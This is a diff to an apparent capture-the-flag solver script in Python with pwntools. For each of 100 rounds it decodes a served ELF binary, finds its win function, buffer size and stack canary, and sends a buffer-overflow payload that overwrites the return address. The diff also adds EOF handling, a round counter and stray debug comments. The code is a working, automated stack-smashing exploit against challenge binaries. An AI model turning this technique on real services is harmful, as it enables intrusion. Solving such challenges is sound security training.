@@ -1,5 +1,5 @@
 #!/usr/bin/env python3
-"""Automated solver (pwntools): wins all 0x100 rounds, one binary per round.
+"""Automated solver (pwntools): wins all 100 rounds, one binary per round.
 
 Usage:
     python3 solve.py <instance-host>     # production, via ncat --ssl :9305
@@ -45,8 +45,12 @@ def main():
     tmp = tempfile.NamedTemporaryFile(delete=False)
     tmp.close()
     try:
+        i = 0
         while True:
-            line = p.recvline()
+            try:
+                line = p.recvline()
+            except EOFError:
+                break
             if not line:
                 break
             if b'Congratulations' in line:
@@ -54,15 +58,21 @@ def main():
                 break
             if line.strip() != b'ELFSTART':
                 continue
-            binary = base64.b64decode(p.recvline().strip())
-            p.recvline()  # ELFEND
+            binary = base64.b64decode(p.recvuntil(b'\nELFEND')[:-len(b'\nELFEND')].strip())
+            # print(binary)
+            # print(binary)
+            # p.recvuntil(b'\nELFEND'[:-len(b'\nELFEND')])  # ELFEND
+            # p.interactive()
             with open(tmp.name, 'wb') as f:
                 f.write(binary)
             win, buf_size, canary = analyze(tmp.name)
             payload = (b'A' * buf_size + p64(canary)
                        + b'B' * 8 + p64(win))
             p.sendline(base64.b64encode(payload))
+            # p.interactive()
+            print(i)
             print(p.recvline().decode(errors='replace').strip())
+            i+=1
     finally:
         os.unlink(tmp.name)
 
